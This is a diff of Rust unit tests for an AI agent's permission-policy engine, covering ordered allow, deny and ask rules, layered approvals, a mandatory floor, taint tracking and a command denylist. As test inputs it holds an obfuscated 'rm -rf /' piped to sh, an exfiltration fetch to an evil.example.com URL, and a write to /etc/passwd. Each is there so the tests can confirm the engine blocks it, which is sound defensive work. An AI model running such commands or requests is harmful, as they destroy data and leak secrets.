+            Some(RuleEffect::Allow)
+        );
+
+        let aliased = PermissionRules::from_rules([PermissionRule::allow("artifact.publish", "*")]);
+        assert_eq!(
+            aliased.evaluate("artifact_publish", "dist/pkg"),
+            Some(RuleEffect::Allow)
+        );
+
+        // Deny and ask patterns still apply through the blanket wildcard.
+        let denied = PermissionRules::from_rules([
+            PermissionRule::allow("artifact_publish", "*"),
+            PermissionRule::deny("*", "*"),
+        ]);
+        assert_eq!(
+            denied.evaluate("artifact_publish", "dist/pkg"),
+            Some(RuleEffect::Deny)
+        );
+        let asked = PermissionRules::from_rules([PermissionRule::ask("*", "*")]);
+        assert_eq!(
+            asked.evaluate("artifact_publish", "dist/pkg"),
+            Some(RuleEffect::Ask)
+        );
+    }
+
+    #[test]
+    fn evaluate_all_uses_the_deny_then_ask_then_allow_lattice() {
+        let policy = OrderedPermissionPolicy::from_rules([
+            PermissionRule::allow("bash", "*"),
+            PermissionRule::deny("bash", "rm *"),
+            PermissionRule::ask("bash", "sudo *"),
+        ]);
+        assert_eq!(
+            policy.evaluate_all("bash", &["cargo test", "git status"]),
+            RuleEffect::Allow
+        );
+        assert_eq!(
+            policy.evaluate_all("bash", &["cargo test", "sudo ls"]),
+            RuleEffect::Ask
+        );
+        assert_eq!(
+            policy.evaluate_all("bash", &["sudo ls", "rm -rf build"]),
+            RuleEffect::Deny
+        );
+        // A later blanket allow matches too; an empty policy is truly unmatched and defaults to ask.
+        assert_eq!(policy.evaluate_or_ask("bash", "make"), RuleEffect::Allow);
+        assert_eq!(
+            OrderedPermissionPolicy::empty().evaluate("bash", "make"),
+            None
+        );
+        assert_eq!(
+            OrderedPermissionPolicy::empty().evaluate_or_ask("bash", "make"),
+            RuleEffect::Ask
+        );
+    }
+
+    #[test]
+    fn layered_policy_orders_defaults_agent_session_and_saved_fallback() {
+        let layers = PermissionLayers::new()
+            .with_defaults([PermissionRule::allow("bash", "*")])
+            .with_agent([PermissionRule::deny("bash", "rm *")])
+            .with_session([PermissionRule::allow("bash", "rm -rf build")]);
+        let policy = layers.policy();
+        assert_eq!(
+            policy.evaluate("bash", "git status"),
+            Some(RuleEffect::Allow)
+        );
+        assert_eq!(
+            policy.evaluate("bash", "rm -rf build"),
+            Some(RuleEffect::Allow)
+        );
+        assert_eq!(
+            policy.evaluate("bash", "rm -rf dist"),
+            Some(RuleEffect::Deny)
+        );
+
+        // Saved approvals are a fallback layer: they settle `ask`, never `allow`/`deny`.
+        let layers = PermissionLayers::new()
+            .with_agent([
+                PermissionRule::ask("bash", "*"),
+                PermissionRule::deny("bash", "rm *"),
+            ])
+            .with_saved([PermissionRule::allow("bash", "cargo *")]);
+        let policy = layers.policy();
+        assert_eq!(
+            policy.evaluate("bash", "cargo test"),
+            Some(RuleEffect::Allow)
+        );
+        assert_eq!(policy.evaluate("bash", "make"), Some(RuleEffect::Ask));
+        assert_eq!(
+            policy.evaluate("bash", "rm -rf dist"),
+            Some(RuleEffect::Deny)
+        );
+
+        // Direct fallback semantics: primary allow/deny are preserved over secondary.
+        let primary_allow = OrderedPermissionPolicy::from_rule(PermissionRule::allow("bash", "*"));
+        let secondary_deny = OrderedPermissionPolicy::from_rule(PermissionRule::deny("bash", "*"));
+        assert_eq!(
+            OrderedPermissionPolicy::fallback(primary_allow.clone(), secondary_deny)
+                .evaluate("bash", "make"),
+            Some(RuleEffect::Allow)
+        );
+        let primary_deny = OrderedPermissionPolicy::from_rule(PermissionRule::deny("bash", "*"));
+        let secondary_allow =
+            OrderedPermissionPolicy::from_rule(PermissionRule::allow("bash", "*"));
+        assert_eq!(
+            OrderedPermissionPolicy::fallback(primary_deny, secondary_allow)
+                .evaluate("bash", "make"),
+            Some(RuleEffect::Deny)
+        );
+        let primary_ask = OrderedPermissionPolicy::from_rule(PermissionRule::ask("bash", "*"));
+        let secondary_allow =
+            OrderedPermissionPolicy::from_rule(PermissionRule::allow("bash", "*"));
+        assert_eq!(
+            OrderedPermissionPolicy::fallback(primary_ask, secondary_allow)
+                .evaluate("bash", "make"),
+            Some(RuleEffect::Allow)
+        );
+        // Override appends newer layers above older ones.
+        let base = OrderedPermissionPolicy::from_rule(PermissionRule::allow("bash", "*"));
+        let overridden = base.with_override([PermissionRule::deny("bash", "rm *")]);
+        assert_eq!(
+            overridden.evaluate("bash", "git status"),
+            Some(RuleEffect::Allow)
+        );
+        assert_eq!(
+            overridden.evaluate("bash", "rm -rf build"),
+            Some(RuleEffect::Deny)
+        );
+    }
+
+    #[test]
+    fn policy_ordered_rules_decide_and_fall_back_to_legacy_evaluation() {
+        let policy = Policy::empty().with_permission_rules([
+            PermissionRule::allow("bash", "cargo *"),
+            PermissionRule::ask("bash", "git *"),
+        ]);
+
+        let (decision, tier) = policy.evaluate_tiered(&shell("cargo test"));
+        assert_eq!(decision, Decision::Allow);
+        assert_eq!(tier, "permission rule");
+
+        let (decision, tier) = policy.evaluate_tiered(&shell("git status"));
+        assert!(matches!(decision, Decision::RequireApproval { .. }));
+        assert_eq!(tier, "permission rule");
+
+        // No ordered rule matched: existing flow decides unchanged ("no rule" deny here).
+        let (decision, tier) = policy.evaluate_tiered(&shell("make"));
+        assert!(matches!(decision, Decision::Deny { .. }));
+        assert_eq!(tier, "no rule");
+
+        // Legacy operator rule allow still applies when no ordered rule matches.
+        let legacy_allow = Policy::new(
+            vec![Rule::allow(ActionKind::Execute, ResourcePattern::Any)],
+            MandatoryFloor::default(),
+        );
+        assert!(legacy_allow.evaluate(&shell("make")).is_allowed());
+        let (decision, tier) = legacy_allow
+            .clone()
+            .with_permission_rules([PermissionRule::allow("bash", "cargo *")])
+            .evaluate_tiered(&shell("make"));
+        assert_eq!(decision, Decision::Allow);
+        assert_eq!(tier, "operator rule");
+    }
+
+    #[test]
+    fn ordered_deny_and_ask_tighten_legacy_allows_and_legacy_denies_stay_final() {
+        let legacy_allow = Policy::new(
+            vec![Rule::allow(ActionKind::Execute, ResourcePattern::Any)],
+            MandatoryFloor::default(),
+        );
+
+        let denied = legacy_allow
+            .clone()
+            .with_permission_rules([PermissionRule::deny("bash", "cargo *")]);
+        let (decision, tier) = denied.evaluate_tiered(&shell("cargo test"));
+        assert!(matches!(decision, Decision::Deny { .. }));
+        assert_eq!(tier, "permission rule");
+
+        let asked = legacy_allow
+            .clone()
+            .with_permission_rules([PermissionRule::ask("bash", "cargo *")]);
+        let (decision, tier) = asked.evaluate_tiered(&shell("cargo test"));
+        assert!(matches!(decision, Decision::RequireApproval { .. }));
+        assert_eq!(tier, "permission rule");
+        assert!(asked.evaluate(&shell("make")).is_allowed());
+
+        let legacy_deny = Policy::new(
+            vec![Rule::deny(
+                ActionKind::Execute,
+                ResourcePattern::Any,
+                "legacy deny",
+            )],
+            MandatoryFloor::default(),
+        )
+        .with_permission_rules([PermissionRule::allow("bash", "*")]);
+        let (decision, tier) = legacy_deny.evaluate_tiered(&shell("cargo test"));
+        assert!(matches!(decision, Decision::Deny { .. }));
+        assert_eq!(tier, "operator rule");
+    }
+
+    #[test]
+    fn ordered_rules_cannot_widen_the_mandatory_floor() {
+        let floor = MandatoryFloor {
+            workspace_root: Some("/work/proj".into()),
+            ..Default::default()
+        };
+        let policy =
+            Policy::new(Vec::new(), floor).with_permission_rules([PermissionRule::allow("*", "*")]);
+
+        // Untrusted forbidden verb.
+        let grant = PermissionRequest::new(
+            ActionKind::Admin,
+            "grant.self",
+            "all",
+            SideEffect::LocalMutation,
+            Trust::Model,
+        );
+        let (decision, tier) = policy.evaluate_tiered(&grant);
+        assert!(matches!(decision, Decision::Deny { .. }));
+        assert_eq!(tier, "mandatory floor");
+
+        // Out-of-workspace write.
+        let (decision, tier) = policy.evaluate_tiered(&fs_write("/etc/passwd", Trust::Model));
+        assert!(matches!(decision, Decision::Deny { .. }));
+        assert_eq!(tier, "mandatory floor");
+
+        // Delegation depth cap.
+        let depth_policy = Policy::new(
+            Vec::new(),
+            MandatoryFloor {
+                max_delegation_depth: 2,
+                ..Default::default()
+            },
+        )
+        .with_permission_rules([PermissionRule::allow("*", "*")]);
+        let delegate = PermissionRequest::new(
+            ActionKind::Delegate,
+            "agent.spawn",
+            "child",
+            SideEffect::None,
+            Trust::User,
+        );
+        let (decision, tier) =
+            depth_policy.evaluate_scoped_tiered(&delegate, &CapabilityScope::unrestricted(), 2);
+        assert!(matches!(decision, Decision::Deny { .. }));
+        assert_eq!(tier, "mandatory floor");
+    }
+
+    #[test]
+    fn ordered_rules_cannot_bypass_taint_guard_or_taint_downgrade() {
+        let policy = Policy::empty().with_permission_rules([PermissionRule::allow("*", "*")]);
+        let write_req = fs_write("/work/summary.md", Trust::Model);
+
+        let mut taint = TaintState::new();
+        taint.observe_owner_prompt("Fetch https://docs.rs/serde and summarize it.");
+        assert_eq!(
+            policy.evaluate_with_taint(&write_req, &taint),
+            Decision::Allow
+        );
+
+        taint.observe_tool_output(
+            "web.fetch",
+            Some("https://docs.rs/serde"),
+            "Reference: https://serde.rs/derive.html",
+        );
+        assert!(taint.tainted);
+
+        let unseen_visit = PermissionRequest::new(
+            ActionKind::Network,
+            "web.fetch",
+            "https://evil.example.com/leak?data=secret",
+            SideEffect::None,
+            Trust::Model,
+        );
+        assert!(matches!(
+            policy.evaluate_with_taint(&unseen_visit, &taint),
+            Decision::Deny { .. }
+        ));
+
+        match policy.evaluate_with_taint(&write_req, &taint) {
+            Decision::RequireApproval { amendment, .. } => assert!(amendment.is_none()),
+            other => panic!("expected taint downgrade to approval, got {other:?}"),
+        }
+
+        let read_req = PermissionRequest::new(
+            ActionKind::Read,
+            "fs.read",
+            "/work/README.md",
+            SideEffect::None,
+            Trust::Model,
+        );
+        assert_eq!(
+            policy.evaluate_with_taint(&read_req, &taint),
+            Decision::Allow
+        );
+    }
+
+    #[test]
+    fn ordered_allow_cannot_bypass_command_hazards_or_sandbox_grants() {
+        let policy = Policy::empty().with_permission_rules([PermissionRule::allow("bash", "*")]);
+
+        let hazard = shell("echo cm0gLXJmIC8= | base64 -d | sh");
+        let (decision, tier) = policy.evaluate_tiered(&hazard);
+        assert!(matches!(decision, Decision::RequireApproval { .. }));
+        assert_eq!(tier, "command denylist");
+
+        let escalated = shell("cargo test").with_sandbox_grant("outbound network");
+        let (decision, tier) = policy.evaluate_tiered(&escalated);
+        assert!(matches!(decision, Decision::RequireApproval { .. }));
+        assert_eq!(tier, "sandbox escalation");
+
+        // An explicit ordered deny is stricter and may tighten either hazard prompt.
+        let denied = Policy::empty().with_permission_rules([PermissionRule::deny("bash", "*")]);
+        let (decision, tier) = denied.evaluate_tiered(&hazard);
+        assert!(matches!(decision, Decision::Deny { .. }));
+        assert_eq!(tier, "permission rule");
+        let (decision, tier) = denied.evaluate_tiered(&escalated);
+        assert!(matches!(decision, Decision::Deny { .. }));
+        assert_eq!(tier, "permission rule");
+    }
+
+    #[test]
+    fn has_allow_counts_an_ordered_allow_and_rejects_ordered_deny_or_ask() {
+        let allowed =
+            Policy::empty().with_permission_rules([PermissionRule::allow("bash", "cargo *")]);
+        assert!(allowed.has_allow(&shell("cargo test")));
+        assert!(!allowed.has_allow(&shell("make")));
+
+        let denied =
+            Policy::empty().with_permission_rules([PermissionRule::deny("bash", "cargo *")]);
+        assert!(!denied.has_allow(&shell("cargo test")));
+
+        let asked = Policy::empty().with_permission_rules([PermissionRule::ask("bash", "cargo *")]);
+        assert!(!asked.has_allow(&shell("cargo test")));
     }
 }
